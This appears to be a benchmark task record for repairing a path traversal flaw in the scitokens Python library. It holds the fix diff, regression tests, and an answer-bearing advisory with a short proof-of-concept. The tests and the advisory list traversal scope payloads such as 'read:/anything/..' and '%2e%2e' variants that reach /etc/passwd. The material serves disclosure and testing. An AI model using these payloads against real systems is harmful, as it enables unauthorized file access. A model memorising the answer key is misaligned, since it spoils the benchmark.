@@ -1,0 +1,178 @@
+{
+  "id": "PYSEC-2026-2277",
+  "aliases": [
+    "CVE-2026-32727",
+    "GHSA-3x2w-63fp-3qvw"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+  "package": "scitokens",
+  "repo": {
+    "owner": "scitokens",
+    "name": "scitokens",
+    "url": "https://github.com/scitokens/scitokens"
+  },
+  "base_commit": "ca2e3edc3b84451458b0e602a5667b725792ac28",
+  "fix_commit": "2d1cc9e42bc944fe0bbc429b85d166e7156d53f9",
+  "python_requires": ">=3.5",
+  "changed_source_files": [
+    "src/scitokens/scitokens.py"
+  ],
+  "changed_test_files": [
+    "tests/test_scitokens.py"
+  ],
+  "source_patch": "diff --git a/src/scitokens/scitokens.py b/src/scitokens/scitokens.py\nindex 001b77a..4897b7b 100644\n--- a/src/scitokens/scitokens.py\n+++ b/src/scitokens/scitokens.py\n@@ -10,6 +10,7 @@ import time\n \n import os\n import jwt\n+import re\n from . import urltools\n import logging\n \n@@ -461,7 +462,7 @@ class InvalidPathError(EnforcementError):\n     Test paths must be absolute paths (start with '/')\n     \"\"\"\n \n-class InvalidAuthorizationResource(EnforcementError):\n+class InvalidAuthorizationResource(ValidationFailure, EnforcementError):\n     \"\"\"\n     A scope was encountered with an invalid authorization.\n \n@@ -678,11 +679,35 @@ class Enforcer(object):\n             path = info[1]\n             if not path.startswith(\"/\"):\n                 raise InvalidAuthorizationResource(\"Token contains a relative path in scope\")\n-            norm_path = urltools.normalize_path(path)\n+            norm_path = self._normalize_scope_path(path)\n         else:\n             norm_path = '/'\n         return (authz, norm_path)\n \n+    @staticmethod\n+    def _decode_scope_path_segment(segment):\n+        normalized_segment = re.sub(\n+            r\"%([0-9A-Fa-f]{2})\",\n+            lambda match: \"%\" + match.group(1).lower(),\n+            segment,\n+        )\n+        return urltools.unquote(normalized_segment, exceptions='/?+#')\n+\n+    @classmethod\n+    def _normalize_scope_path(cls, path):\n+        for segment in path.split(\"/\"):\n+            if cls._decode_scope_path_segment(segment) == \"..\":\n+                raise InvalidAuthorizationResource(\"Token contains path traversal in scope\")\n+        normalized = urltools.normalize_path(path)\n+        # Defense-in-depth: verify the normalized path hasn't escaped root\n+        # via double-encoding or other tricks that bypass the segment check.\n+        if not normalized.startswith(\"/\"):\n+            raise InvalidAuthorizationResource(\"Token contains path traversal in scope\")\n+        for segment in normalized.split(\"/\"):\n+            if segment == \"..\":\n+                raise InvalidAuthorizationResource(\"Token contains path traversal in scope\")\n+        return normalized\n+\n     @staticmethod\n     def _scope_path_matches(requested_path, allowed_path):\n         if allowed_path == '/':\n",
+  "test_patch": "diff --git a/tests/test_scitokens.py b/tests/test_scitokens.py\nindex 62f7c6a..e10462b 100644\n--- a/tests/test_scitokens.py\n+++ b/tests/test_scitokens.py\n@@ -221,6 +221,28 @@ class TestEnforcer(unittest.TestCase):\n         self.assertTrue(enf.test(self._token, \"read\", \"//john//file\"), msg=enf.last_failure)\n         self.assertFalse(enf.test(self._token, \"read\", \"//johnathan\"), msg=enf.last_failure)\n \n+    def test_enforce_scp_path_traversal(self):\n+        enf = scitokens.Enforcer(self._test_issuer)\n+        enf.add_validator(\"foo\", self.always_accept)\n+\n+        bad_scopes = [\n+            (\"read:/home/user1/..\", \"/home/user2\"),\n+            (\"read:/anything/..\", \"/etc/passwd\"),\n+            (\"read:/foo/%2e%2e/bar\", \"/bar\"),\n+            (\"read:/foo/.%2e/bar\", \"/bar\"),\n+            (\"read:/foo/%2e./bar\", \"/bar\"),\n+            (\"read:/foo/%2E%2E/bar\", \"/bar\"),\n+        ]\n+\n+        for scope, requested_path in bad_scopes:\n+            self._token[\"scp\"] = scope\n+            self.assertFalse(enf.test(self._token, \"read\", requested_path), msg=enf.last_failure)\n+            self.assertIn(\"path traversal\", enf.last_failure)\n+\n+        self._token[\"scp\"] = \"read:/foo/%2e%2e/bar\"\n+        with self.assertRaises(scitokens.scitokens.InvalidAuthorizationResource):\n+            enf.generate_acls(self._token)\n+\n     def test_issuer(self):\n         \"\"\"\n         Test the issuer claim, with support for multiple valid issuers.\n@@ -303,6 +325,74 @@ class TestEnforcer(unittest.TestCase):\n         self.assertTrue(enf.test(self._token, \"read\", \"//john//file\"), msg=enf.last_failure)\n         self.assertFalse(enf.test(self._token, \"read\", \"//johnathan\"), msg=enf.last_failure)\n \n+    def test_enforce_scope_path_traversal(self):\n+        enf = scitokens.Enforcer(self._test_issuer)\n+        enf.add_validator(\"foo\", self.always_accept)\n+\n+        bad_scopes = [\n+            (\"read:/home/user1/..\", \"/home/user2\"),\n+            (\"read:/anything/..\", \"/etc/passwd\"),\n+            (\"read:/foo/%2e%2e/bar\", \"/bar\"),\n+            (\"read:/foo/.%2e/bar\", \"/bar\"),\n+            (\"read:/foo/%2e./bar\", \"/bar\"),\n+            (\"read:/foo/%2E%2E/bar\", \"/bar\"),\n+        ]\n+\n+        for scope, requested_path in bad_scopes:\n+            self._token[\"scope\"] = scope\n+            self.assertFalse(enf.test(self._token, \"read\", requested_path), msg=enf.last_failure)\n+            self.assertIn(\"path traversal\", enf.last_failure)\n+\n+        self._token[\"scope\"] = \"read:/foo/%2e%2e/bar\"\n+        with self.assertRaises(scitokens.scitokens.InvalidAuthorizationResource):\n+            enf.generate_acls(self._token)\n+\n+    def test_enforce_scope_path_traversal_double_encoded(self):\n+        \"\"\"\n+        Defense-in-depth: double-encoded and other encoding variations must\n+        not allow path traversal even if the pre-normalization segment check\n+        doesn't catch them.\n+        \"\"\"\n+        enf = scitokens.Enforcer(self._test_issuer)\n+        enf.add_validator(\"foo\", self.always_accept)\n+\n+        # Double-encoded '..' (%252e%252e decodes once to %2e%2e)\n+        # These should either be caught or treated as opaque literal segments\n+        # — never resolved to actual '..' traversal.\n+        double_encoded_scopes = [\n+            \"read:/foo/%252e%252e/bar\",\n+            \"read:/foo/%252E%252E/bar\",\n+            \"read:/foo/%252e./bar\",\n+            \"read:/foo/.%252e/bar\",\n+        ]\n+        for scope in double_encoded_scopes:\n+            self._token[\"scope\"] = scope\n+            # Must not grant access to /bar (the traversed path)\n+            self.assertFalse(\n+                enf.test(self._token, \"read\", \"/bar\"),\n+                msg=\"Scope {!r} should not grant access to /bar\".format(scope),\n+            )\n+\n+    def test_normalize_scope_path_rejects_traversal(self):\n+        \"\"\"\n+        Test that _normalize_scope_path rejects traversal and encoded\n+        traversal paths, and still accepts benign normalized paths.\n+        \"\"\"\n+        enforcer_cls = scitokens.scitokens.Enforcer\n+\n+        # These should all be rejected\n+        for bad_path in [\"/a/../b\", \"/a/%2e%2e/b\", \"/a/.%2e/b\", \"/a/%2e./b\"]:\n+            with self.assertRaises(\n+                scitokens.scitokens.InvalidAuthorizationResource,\n+                msg=\"Path {!r} should be rejected\".format(bad_path),\n+            ):\n+                enforcer_cls._normalize_scope_path(bad_path)\n+\n+        # Valid paths must still work\n+        for good_path in [\"/a/b/c\", \"/a/b/../c\".replace(\"..\", \"safe\"), \"/\", \"/a/\"]:\n+            result = enforcer_cls._normalize_scope_path(good_path)\n+            self.assertTrue(result.startswith(\"/\"))\n+\n \n     def test_aud(self):\n         \"\"\"\n@@ -411,6 +501,10 @@ class TestEnforcer(unittest.TestCase):\n         with self.assertRaises(scitokens.scitokens.InvalidAuthorizationResource):\n             print(enf.generate_acls(self._token))\n \n+        self._token['scope'] = 'read:/foo/%2e%2e/bar'\n+        with self.assertRaises(scitokens.scitokens.InvalidAuthorizationResource):\n+            enf.generate_acls(self._token)\n+\n     def test_sub(self):\n         \"\"\"\n         Verify that tokens with the `sub` set are accepted.\n",
+  "summary": "",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `scitokens` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_scitokens.TestEnforcer::test_enforce_scope_path_traversal",
+    "tests.test_scitokens.TestEnforcer::test_enforce_scp_path_traversal",
+    "tests.test_scitokens.TestEnforcer::test_gen_acls",
+    "tests.test_scitokens.TestEnforcer::test_normalize_scope_path_rejects_traversal"
+  ],
+  "p2p_tests": [
+    "tests.test_scitokens.TestEnforcer::test_aud",
+    "tests.test_scitokens.TestEnforcer::test_enforce",
+    "tests.test_scitokens.TestEnforcer::test_enforce_scope",
+    "tests.test_scitokens.TestEnforcer::test_enforce_scope_path_boundaries",
+    "tests.test_scitokens.TestEnforcer::test_enforce_scope_path_traversal_double_encoded",
+    "tests.test_scitokens.TestEnforcer::test_enforce_scp_path_boundaries",
+    "tests.test_scitokens.TestEnforcer::test_enforce_v2",
+    "tests.test_scitokens.TestEnforcer::test_getitem",
+    "tests.test_scitokens.TestEnforcer::test_issuer",
+    "tests.test_scitokens.TestEnforcer::test_multiple_aud",
+    "tests.test_scitokens.TestEnforcer::test_sub",
+    "tests.test_scitokens.TestEnforcer::test_v2",
+    "tests.test_scitokens.TestValidation::test_valid"
+  ],
+  "test_files": [
+    "tests/test_scitokens.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 13,
+  "n_after_pass": 17,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "cryptography==50.0.2",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==24.0",
+    "pluggy==1.7.0",
+    "pycparser==3.12",
+    "Pygments==2.21.0",
+    "PyJWT==2.15.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==4.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-2277",
+      "summary": "",
+      "details": "SciTokens is a reference library for generating and using SciTokens. Prior to version 1.9.7, the Enforcer is vulnerable to a path traversal attack where an attacker can use dot-dot (..) in the scope claim of a token to escape the intended directory restriction. This occurs because the library normalizes both the authorized path (from the token) and the requested path (from the application) before comparing them using startswith. This issue has been patched in version 1.9.7.",
+      "aliases": [
+        "CVE-2026-32727",
+        "GHSA-3x2w-63fp-3qvw"
+      ],
+      "published": "2026-03-31T03:15:57.340Z",
+      "modified": "2026-07-13T07:15:42.375575025Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "scitokens",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.9.7"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/scitokens/scitokens/releases/tag/v1.9.7"
+        },
+        {
+          "type": "REPORT",
+          "url": "https://github.com/scitokens/scitokens/pull/230"
+        },
+        {
+          "type": "FIX",
+          "url": "https://github.com/scitokens/scitokens/commit/2d1cc9e42bc944fe0bbc429b85d166e7156d53f9"
+        },
+        {
+          "type": "EVIDENCE",
+          "url": "https://github.com/scitokens/scitokens/security/advisories/GHSA-3x2w-63fp-3qvw"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-2277",
+      "related_advisories": [
+        {
+          "id": "GHSA-3x2w-63fp-3qvw",
+          "summary": "SciTokens has an Authorization Bypass via Path Traversal in Scope Validation",
+          "details": "### Summary\nThe `Enforcer` is vulnerable to a path traversal attack where an attacker can use dot-dot (`..`) in the `scope` claim of a token to escape the intended directory restriction. This occurs because the library normalizes both the authorized path (from the token) and the requested path (from the application) before comparing them using `startswith`.\n\n### Details\n**File:** `src/scitokens/scitokens.py`  \n**Methods:** `_check_scope`, `_scope_path_matches`  \n**File:** `src/scitokens/urltools.py`  \n**Method:** `normalize_path`\n\n## Description\nWhen a token is verified, the `Enforcer` extracts the authorized path from the `scope` or `scp` claim. This path is passed through `urltools.normalize_path`, which uses `posixpath.normpath` to resolve relative segments.\n\nIf a token has a scope like `read:/home/user1/..`, the normalization process converts this to `/home`. When the enforcer checks if a request for `/home/user2` is authorized, it compares it against the normalized path `/home`.\n\n### Vulnerable Logic Flow:\n\n1.  **Normalization:** In `_check_scope`, the path `/home/user1/..` is normalized to `/home`.\n2.  **Comparison:** In `_scope_path_matches`, the requested path `/home/user2` is checked against the allowed path `/home`:\n    ```python\n    return requested_path.startswith(allowed_path + '/')\n    # \"/home/user2\".startswith(\"/home/\") is True\n    ```\n\n### Bypassing with URL Encoding:\nSince `normalize_path` unquotes the path before normalizing, an attacker can also use URL-encoded dots (e.g., `%2e%2e`) to hide the traversal from simple string filters that don't account for encoding.\n\n### Root Traversal:\nA scope like `read:/anything/..` normalizes to `read:/`, which grants access to the entire file system (or whatever resource space the enforcer is guarding).\n\n## Impact\nAn attacker who can influence the `scope` claim (e.g., in environments where tokens are issued with user-provided sub-paths) can gain access to directories and files outside of their intended authorization.\n\n## Proof of Concept\nThe following examples demonstrate the bypass (see `poc_path_traversal.py` for a full reproduction):\n\n- **Scope:** `read:/home/user1/..` -> **Access Granted to:** `/home/user2`\n- **Scope:** `read:/anything/..` -> **Access Granted to:** `/etc/passwd`\n- **Scope:** `read:/foo/%2e%2e/bar` -> **Access Granted to:** `/bar`\n```\n\n\nimport scitokens\nimport os\nimport sys\n\n# Ensure we can import from src\nif os.path.exists(\"src\"):\n    sys.path.append(\"src\")\n\ndef test_path_traversal_bypass():\n    print(\"--- Proof of Concept: Path Traversal in Scope Validation ---\")\n    \n    issuer = \"https://scitokens.org\"\n    enforcer = scitokens.Enforcer(issuer)\n    \n    # Imagine an application that expects to restrict a user to their own directory: /home/user1\n    # The application validates that the token has 'read' access to /home/user1\n    \n    # MALICIOUS TOKEN\n    # An attacker provides a token with a scope that uses '..' to traverse up.\n    # 'read:/home/user1/..' effectively resolves to 'read:/home'\n    token = scitokens.SciToken()\n    token['iss'] = issuer\n    token['scope'] = \"read:/home/user1/..\"\n    \n    # VICTIM PATH\n    # The attacker tries to access a sibling directory (another user's data)\n    requested_path = \"/home/user2\"\n    \n    print(f\"Token scope: {token['scope']}\")\n    print(f\"Requested path: {requested_path}\")\n    \n    # Internal normalization in Scitokens 1.9.6:\n    # urltools.normalize_path(\"/home/user1/..\") -> \"/home\"\n    # urltools.normalize_path(\"/home/user2\") -> \"/home/user2\"\n    # Since \"/home/user2\".startswith(\"/home\") is True, access is granted.\n    \n    print(\"\\nTesting authorization...\")\n    is_authorized = enforcer.test(token, \"read\", requested_path)\n    \n    print(f\"Is authorized: {is_authorized}\")\n    \n    if is_authorized:\n        print(\"\\n[VULNERABILITY CONFIRMED]\")\n        print(f\"The Enforcer ALLOWED access to {requested_path}\")\n        print(f\"even though the scope was nominally restricted to /home/user1/..\")\n        print(\"This bypasses the intended directory isolation.\")\n    else:\n        print(\"\\n[VULNERABILITY NOT REPRODUCED]\")\n        print(\"The Enforcer blocked the access attempt.\")\n\n    # Another example: Root traversal\n    print(\"\\n--- Example 2: Root Traversal ---\")\n    token['scope'] = \"read:/anything/..\" # Resolves to /\n    requested_path = \"/etc/passwd\" # Or any sensitive path\n    \n    print(f\"Token scope: {token['scope']}\")\n    print(f\"Requested path: {requested_path}\")\n    \n    is_authorized = enforcer.test(token, \"read\", requested_path)\n    print(f\"Is authorized: {is_authorized}\")\n    \n    if is_authorized:\n        print(\"[VULNERABILITY CONFIRMED] Root traversal allowed access to ALL paths!\")\n\nif __name__ == \"__main__\":\n    test_path_traversal_bypass()\n\n```\n\n\n## Recommended Fix\nValidate that the path in the scope does not contain `..` components **after unquoting** but **before normalization**. Additionally, ensure that any validation errors raised during this process are subclasses of `ValidationFailure` so they are correctly handled by the `Enforcer.test` method.",
+          "source": "https://api.osv.dev/v1/vulns/GHSA-3x2w-63fp-3qvw"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "2d1cc9e42bc944fe0bbc429b85d166e7156d53f9",
+      "authored_at": "2026-03-13T15:32:05-05:00",
+      "committed_at": "2026-03-13T15:32:05-05:00",
+      "message": "Merge pull request #230 from djw8605/fix-path-transversal\n\nImplement path traversal protection in Enforcer and add corresponding unit tests",
+      "url": "https://github.com/scitokens/scitokens/commit/2d1cc9e42bc944fe0bbc429b85d166e7156d53f9"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 230,
+        "url": "https://github.com/scitokens/scitokens/pull/230",
+        "title": "Implement path traversal protection in Enforcer and add corresponding unit tests",
+        "body": "",
+        "merged_at": "2026-03-13T20:32:06Z",
+        "merge_commit_sha": "2d1cc9e42bc944fe0bbc429b85d166e7156d53f9"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T01:34:40+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
